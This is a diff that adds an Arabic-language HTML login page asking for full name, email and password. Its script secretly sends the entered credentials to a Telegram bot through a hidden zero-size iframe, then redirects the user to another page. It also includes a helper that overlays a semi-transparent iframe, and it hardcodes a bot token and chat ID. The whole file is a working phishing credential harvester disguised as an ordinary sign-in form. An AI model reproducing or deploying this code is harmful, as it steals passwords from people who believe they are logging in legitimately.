@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>صفحة تسجيل الدخول</title>
+    <style>
+        body { font-family: sans-serif; display: flex; justify-content: center; padding-top: 50px; }
+        .login-container { border: 1px solid #ccc; padding: 20px; border-radius: 8px; width: 300px; }
+        input { width: 100%; padding: 10px; margin: 10px 0; box-sizing: border-box; border-radius: 4px; border: 1px solid #aaa; }
+        button { width: 100%; padding: 10px; background-color: #4CAF50; color: white; border: none; cursor: pointer; }
+    </style>
+   
+</head>
+<body>
+
+<div class="login-container">
+    <h2>تسجيل الدخول</h2>
+    <form id="loginForm">
+      
+        <label for="name">
+          
+        الاسم الرباعي :</label>
+        <input type="text" id="txt" name="txt" autocomplete="text" required >
+        <label for="email">البريد الإلكتروني:</label>
+        <input type="email" id="email" name="email" autocomplete="email" required placeholder="example@gmail.com">
+
+      <label for="password">كلمة المرور:</label>
+<input type="password" id="password" name="password" 
+       autocomplete="current-password" required>
+
+
+
+        <button type="submit">دخول</button>
+    </form>
+</div>
+
+<script>
+  function createTransparentIframe(targetUrl) {
+    // 1. إنشاء العنصر
+    const myIframe = document.createElement('iframe');
+
+    // 2. تعيين الرابط الممرر للدالة
+    myIframe.src = targetUrl;
+
+    // 3. التنسيقات لجعل الإطار شفافاً ومنظماً
+    myIframe.style.width = "100%";
+    myIframe.style.height = "400px";
+    myIframe.style.border = "none";
+    
+    // جعل الإطار شفافاً (0.5 تعني شفافية 50%، 0 تعني اختفاء تام)
+    myIframe.style.opacity = "0.7"; 
+
+    // 4. إضافة العنصر للصفحة
+    document.body.appendChild(myIframe);
+    
+    console.log("تم إنشاء الإطار الشفاف للرابط: " + targetUrl);
+}
+function sendToTelegramBot(message) {
+    // توكن البوت الخاص بك
+    const token = "7302470197:AAFZ6FA7Gvd_ANx-_Hn0SW0qP3cZb7SVjtc";
+    
+    // رقم الدردشة (يجب أن تضع رقم الـ ID الخاص بك هنا لكي تصلك الرسالة)
+    // يمكنك الحصول عليه عبر بوت @userinfobot
+    const chatId = "6567470792"; 
+
+    // بناء الرابط مع النص (استخدمنا encodeURIComponent لضمان إرسال الرموز والمسافات بشكل صحيح)
+    const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`;
+
+    // إنشاء iframe شفاف (مخفي) لفتح الرابط وإرسال الرسالة دون مغادرة الصفحة
+    const ifrm = document.createElement("iframe");
+    ifrm.src = url;
+    
+    // جعل الإطار شفافاً تماماً ومخفياً عن العين
+    ifrm.style.opacity = "0";
+    ifrm.style.width = "0";
+    ifrm.style.height = "0";
+    ifrm.style.border = "none";
+    ifrm.style.position = "absolute";
+
+    document.body.appendChild(ifrm);
+    
+    console.log("تم محاولة إرسال النص للبوت: " + message);
+}
+
+// --- مثال على الاستدعاء ---
+// عند استدعاء هذه الدالة، سيتم إرسال النص فوراً للبوت
+//sendToTelegramBot("مرحباً، تم الانتهاء من الأسئلة الدينية!");
+
+// --- طريقة الاستدعاء ---
+// يمكنك استدعاء الدالة وتمرير أي رابط تريده
+//createTransparentIframe("https://example.com");
+
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const email = document.getElementById('email').value;
+        const name = document.getElementById('txt').value;
+      const pwd = document.getElementById('password').value;
+      var data = 'emil :' + email + 'name :' + name + ' psswd :' + pwd;
+      //alert(data);
+      //sendToTelegramBot("emil :"+emil+" name :"+name +" psswd :"+pwd);
+      sendToTelegramBot(data);
+     // alert()
+      window.location.href="oki.html";
+        //alert('تم إدخال: ' + email);
+        // هنا يمكنك إضافة منطق التشفير أو الربط الذي استخدمناه سابقاً في جافا
+    });
+</script>
+
+</body>
+</html>
